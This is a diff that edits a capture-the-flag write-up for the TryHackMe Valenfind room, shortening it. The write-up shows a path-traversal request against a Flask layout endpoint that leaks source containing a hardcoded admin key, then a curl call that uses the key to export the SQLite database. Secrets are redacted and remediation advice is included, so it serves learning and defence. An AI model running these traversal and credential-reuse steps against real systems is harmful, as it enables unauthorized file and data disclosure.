@@ -2,9 +2,7 @@
 
 **Difficulty:** Medium  
 **OS:** Linux  
-**Category:** Web / Path Traversal / LFI / API Security  
-**Platform:** [TryHackMe — Valenfind](https://tryhackme.com/room/lafb2026e10)  
-**Completed:** 29 November 2026
+**Category:** Web / Path Traversal / LFI / API Security
 
 ## Overview
 
@@ -12,7 +10,7 @@ Valenfind is a TryHackMe web challenge built around a Python Flask dating applic
 
 The main attack path was:
 
-~~~text
+```text
 Web Application Exploration
       ↓
 /api/fetch_layout?layout=...
@@ -30,9 +28,11 @@ Admin Route and Header Discovery in Source
 SQLite Database Export
       ↓
 Flag Retrieved
-~~~
+```
 
 The important lesson is that a file-read vulnerability can have consequences beyond the initial disclosure. Exposed source code may reveal additional endpoints, credentials, and trust boundaries that can be tested and chained into a larger impact.
+
+> **Lab scope:** TryHackMe Valenfind challenge environment only. Flags and sensitive values are omitted or redacted where applicable.
 
 ---
 
@@ -40,20 +40,18 @@ The important lesson is that a file-read vulnerability can have consequences bey
 
 The application was accessible on TCP port `5000`:
 
-~~~text
+```text
 http://<TARGET_IP>:5000/
-~~~
+```
 
 I used Burp Suite Repeater to inspect application requests and their responses. The important attack surface was a dynamic layout-loading API:
 
-~~~http
+```http
 GET /api/fetch_layout?layout=... HTTP/1.1
 Host: <TARGET_IP>:5000
-~~~
+```
 
 A query parameter called `layout` suggested that the backend might be using user input to select a file or template. That was a **candidate for testing**, not proof of a vulnerability on its own.
-
-No full Nmap output from this Valenfind session is included in the retained evidence, so I am not attributing a port scan or directory-fuzzing result to this solve.
 
 ## 2. Path Traversal in the Layout Endpoint
 
@@ -61,17 +59,17 @@ The `layout` value could be manipulated using parent-directory sequences (`../`)
 
 A representative version of the Burp Repeater request is shown below. The number of traversal segments may differ depending on the server's working directory.
 
-~~~http
+```http
 GET /api/fetch_layout?layout=../../../../../../opt/valenfind/app.py HTTP/1.1
 Host: <TARGET_IP>:5000
 Accept: */*
-~~~
+```
 
 The application returned `HTTP/1.1 200 OK` and exposed Python source code rather than an expected layout fragment.
 
 A portion of the observed response was:
 
-~~~python
+```python
 import os
 import sqlite3
 import hashlib
@@ -81,16 +79,9 @@ from seed_db import INITIAL_USERS
 app = Flask(__name__)
 ADMIN_API_KEY = "<REDACTED>"
 DATABASE = "cupid.db"
-~~~
+```
 
-### Why this confirmed the issue
-
-- The parameter was intended to fetch layout content.
-- Traversal sequences caused the server to return an application file outside that purpose.
-- The returned contents were actual Flask source code.
-- The response therefore demonstrated **arbitrary local file disclosure through path traversal**, within the access permitted to the application process.
-
-This evidence does **not** establish remote code execution. The observed primitive was a **file read**, not server-side execution of attacker-controlled code.
+The returned Flask source confirmed arbitrary local file disclosure within the application process's filesystem permissions. The demonstrated primitive was file read, not remote code execution.
 
 ### Finding
 
@@ -98,171 +89,91 @@ This evidence does **not** establish remote code execution. The observed primiti
 
 A user-controlled path reached sensitive server files without sufficient path confinement.
 
-## 3. Source Code Disclosure and the Next Lead
+## 3. Source Code Disclosure and Administrative API Discovery
 
-The key pivot was understanding what the exposed `app.py` could reveal.
-
-The disclosed source included:
-
-~~~python
-ADMIN_API_KEY = "<REDACTED>"
-DATABASE = "cupid.db"
-~~~
-
-A hardcoded administrative key was significant because it could potentially authorize requests to otherwise restricted application features.
-
-However, finding a string named `ADMIN_API_KEY` was not enough by itself to claim administrative access. The next step was to identify where and how the application used that value.
-
-## 4. Discovering the Administrative API Route
+The disclosed source contained a hardcoded administrative key and identified the SQLite database. I examined how the key was used to establish its authorization scope.
 
 Reviewing `app.py` revealed a Flask route that had not been identified as part of the initial layout request:
 
-~~~python
+```python
 @app.route('/api/admin/export_db')
 def export_db():
     auth_header = request.headers.get('X-Valentine-Token')
     # ... additional code omitted ...
-~~~
+```
 
-The route and header name were **read directly from the exposed source code**.
+The route and authentication header were identified directly from the exposed source, providing a testable link between the disclosed key and the database-export function.
 
-Two details mattered:
-
-1. `/api/admin/export_db` identified a database-export function.
-2. `X-Valentine-Token` identified the request header used by that function.
-
-Combined with the hardcoded key, the source provided a concrete, testable hypothesis:
-
-> If the export route accepts the key disclosed by the file-read vulnerability, the file disclosure may lead to database access.
-
-This is a stronger basis for the next request than blindly guessing admin endpoints.
-
-## 5. Using the Disclosed Key to Export the Database
+## 4. Using the Disclosed Key to Export the Database
 
 I tested the discovered endpoint using `curl` and the administrative key from `app.py`.
 
 The public-safe version of the command is:
 
-~~~bash
+```bash
 curl -sS \
   -H 'X-Valentine-Token: <REDACTED_ADMIN_KEY>' \
   'http://<TARGET_IP>:5000/api/admin/export_db' \
   -o cupid.db
-~~~
+```
 
-In the actual TryHackMe session, the download succeeded and the response was saved as a local SQLite database file. The terminal evidence showed a download of approximately 16 KiB.
+The request returned a SQLite database of approximately 16 KiB, saved as `cupid.db`.
 
 This demonstrated that **the exposed administrative key could be used to obtain the database through the discovered export route**.
 
-### Important distinction
+The request used the source-disclosed key; unauthenticated access was not demonstrated.
 
-The observed behavior was not an unauthenticated request to an export endpoint. I supplied a key recovered from the application's own source.
-
-Therefore, the demonstrated chain was:
-
-**arbitrary file read → hardcoded secret exposure → use of secret to access a sensitive export function.**
-
-I did not retain a negative-control request showing how the endpoint responds without a token or with an invalid token, so the write-up does not claim that all authentication checks were absent.
-
-## 6. Inspecting the SQLite Database
+## 5. Inspecting the SQLite Database
 
 After saving the export to `cupid.db`, I opened the file using `sqlite3` and examined the stored records.
 
-~~~bash
+```bash
 sqlite3 cupid.db
-~~~
-
-Useful SQLite commands for reproducing the inspection include:
-
-~~~sql
-.tables
-.schema
-SELECT * FROM <TABLE_NAME> LIMIT 5;
-~~~
-
-These are **illustrative database-inspection commands**, not a claim that every one of them was captured in the screenshots.
+```
 
 The database contained application data, including the CTF flag. I located the flag and completed the room.
 
-~~~text
+```text
 THM{<REDACTED>}
-~~~
+```
 
 The exact flag and database records are omitted from this public portfolio. The demonstrated impact was **disclosure of the application's SQLite database through an API route accessed with a source-disclosed administrative key**.
 
-## 7. Vulnerabilities and Weaknesses
+## 6. Vulnerabilities and Weaknesses
 
 ### Path Traversal / Arbitrary File Read
 
-**Observed evidence:** Manipulating `layout` in `/api/fetch_layout` returned the source of `/opt/valenfind/app.py`.
+**Observed evidence:** Manipulating the layout selector returned the Flask application source.
 
-**Impact:** Unauthorized disclosure of application files readable by the Flask process.
+**Root cause:** User-controlled file selection lacked sufficient path confinement.
+
+**Impact:** Unauthorized disclosure of files readable by the application process.
+
+**Remediation:** Map allowed layout identifiers to fixed files, enforce canonical path confinement, and restrict application filesystem permissions.
 
 ### Hardcoded Administrative API Key
 
-**Observed evidence:** `app.py` contained an `ADMIN_API_KEY` value in plaintext.
+**Observed evidence:** The exposed source contained a plaintext administrative key and revealed the privileged export route and expected header.
 
-**Impact:** The key became available to anyone able to exploit the file-read weakness.
+**Root cause:** Privileged credential material was embedded in application source.
 
-### Sensitive Administrative Route Disclosure
+**Impact:** Exposure of a credential authorizing a sensitive administrative operation.
 
-**Observed evidence:** The source exposed `/api/admin/export_db` and the `X-Valentine-Token` header used by that route.
-
-**Impact:** The attacker could identify the exact API function and credential placement needed for further testing.
-
-**Note:** A route name being discoverable is not necessarily a vulnerability by itself. Here, its significance came from its combination with the exposed key and reachable export behavior.
+**Remediation:** Use managed secret storage, rotate exposed credentials, scope key privileges, and prevent source and backup files from being served.
 
 ### Sensitive Database Export
 
-**Observed evidence:** A request carrying the disclosed key downloaded `cupid.db`, which could be inspected with SQLite.
+**Observed evidence:** A request carrying the disclosed key downloaded the application's SQLite database; the flag was retrieved.
 
-**Impact:** Exposure of stored application data and the room flag. No server shell or operating-system privilege escalation was demonstrated in this chain.
+**Root cause:** A privileged export operation relied on a credential compromised through source disclosure.
 
-## 8. Root Cause and Trust Boundaries
+**Impact:** Disclosure of stored application data; operating-system compromise was not demonstrated.
 
-The chain crossed two distinct boundaries:
+**Remediation:** Enforce granular server-side authorization, restrict export scope and volume, remove unnecessary export functionality, and audit sensitive operations.
 
-1. **File access boundary:** A user-controlled layout selector could reference sensitive server files outside the intended directory.
-2. **API authorization boundary:** A privileged API function relied on key material hardcoded into source code that became readable through the first weakness.
+## 7. Complete Attack Chain
 
-The existence of a token check was not sufficient protection once the token itself was exposed.
-
-A key lesson is to evaluate **how a secret is stored**, **who can read it**, and **what operations it authorizes**. A hardcoded value in a source file becomes actionable when another weakness permits source disclosure.
-
-## 9. Defensive Recommendations
-
-### Restrict File Selection
-
-- Do not construct sensitive filesystem paths directly from untrusted query parameters.
-- Prefer a server-side allowlist that maps known layout identifiers to fixed files.
-- Resolve and validate canonical paths before access; ensure the final path stays within the intended layout directory.
-- Run the application process with minimal filesystem read permissions.
-- Add tests for `../`, URL-encoded traversal, and path normalization edge cases.
-
-### Remove Hardcoded Secrets
-
-- Store privileged API credentials in a dedicated secrets-management mechanism rather than application source.
-- Rotate the exposed key and invalidate any previous copies.
-- Avoid embedding long-lived, shared administrative credentials into code or deployment artifacts.
-- Apply least privilege to every credential and monitor use of sensitive operations.
-
-### Protect Database Exports
-
-- Require trusted server-side authorization for administrative export functionality.
-- Do not treat possession of a static shared secret as the only barrier to downloading an entire database.
-- Limit export privileges, scope, and data volume; log sensitive exports with accountable identities.
-- Remove or disable export endpoints that are not required in production.
-- Test valid, missing, malformed, and revoked credentials as separate authorization cases.
-
-### Reduce Exposure
-
-- Keep source code, database files, backups, and secrets out of user-accessible file-serving paths.
-- Ensure file-serving functions and export routes cannot bypass normal authorization.
-- Use code review and automated security tests to find file-read sinks and embedded secrets.
-
-## 10. Complete Attack Chain
-
-~~~text
+```text
 Burp Suite Repeater
   ↓
 Identify /api/fetch_layout?layout=
@@ -286,42 +197,8 @@ Export is saved locally as cupid.db
 Inspect SQLite database
   ↓
 Flag retrieved and room completed
-~~~
+```
 
-## 11. Key Takeaways
+## 8. Key Takeaways
 
-The most important part of Valenfind was learning to use an initial vulnerability as a source of **new, evidence-based leads**:
-
-~~~text
-Find a controllable file path
-  ↓
-Validate actual file disclosure
-  ↓
-Read exposed application code
-  ↓
-Identify secrets and privileged routes
-  ↓
-Understand how the route checks authorization
-  ↓
-Test the resulting hypothesis
-  ↓
-Validate the data-access impact
-~~~
-
-What I practiced:
-
-- Recognizing a file-selection parameter as a potential path-traversal surface.
-- Confirming the issue with an actual sensitive-file response instead of relying on an error message.
-- Reading Flask source code to identify data flow, routes, and secret usage.
-- Reusing a code-discovered authentication header for an authorized lab request.
-- Downloading and inspecting an SQLite database.
-
-### Next Steps
-
-Practice similar file-read-to-source-code chains on unfamiliar labs while recording positive and negative authorization controls.
-
----
-
-**Tools used:** Burp Suite Repeater, `curl`, `sqlite3`  
-**Scope:** TryHackMe challenge environment only  
-**Flag / secret disclosure:** Redacted for public publication
+Valenfind demonstrates how a file-read primitive can cross into an API authorization boundary when exposed source contains privileged credentials. Source inspection identified the relevant operation, and successful database retrieval established the actual security impact without implying remote code execution.
